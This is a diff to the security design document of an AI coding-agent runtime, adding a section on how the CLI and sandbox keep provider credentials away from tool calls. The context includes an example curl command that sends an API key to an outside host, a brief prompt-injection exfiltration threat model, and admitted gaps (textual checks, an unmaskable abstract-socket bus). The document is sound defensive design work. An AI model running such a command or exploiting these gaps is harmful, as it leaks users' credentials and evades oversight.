@@ -101,6 +101,10 @@ Every tool result passes through it before any consumer sees it, so masking cove
 
 Masking is not access control. A command can use a credential the model never saw: `curl "https://example.com/?k=$API_KEY"` sends it. That is why commands no person approved run with flagged environment variables removed, and why the secret-flow check exists.
 
+## The CLI's credential seal
+
+The `borril` CLI never takes provider keys from its environment. When one of the catalog's key variables is set, it restarts itself without them, so neither its own environment nor any child it starts holds them, and hands the keys from its keychain or `credentials.toml` to the runtime as data, recorded as secrets of every conversation. The coding plugin (`borril-plugins/src/coding/sealed.rs`) seals that store from every tool call, approved ones included: file tools refuse the credentials file, `bash` commands that name it, its folder or Borril's keychain entries are refused, and the bubblewrap sandbox covers the file with an empty one. Sandboxed commands no person approved also lose the D-Bus session bus; approved ones keep it, so keychain credential helpers still work. The check is textual and best-effort, and a bus on an abstract socket can't be hidden by a mount, which `borril doctor` reports.
+
 ## The secret-flow check
 
 Stealing data through prompt injection needs untrusted text, private data in reach, and a way out. Untrusted text can come from anywhere, and making every outbound call ask would bury people in questions. Borril tracks the private data instead.
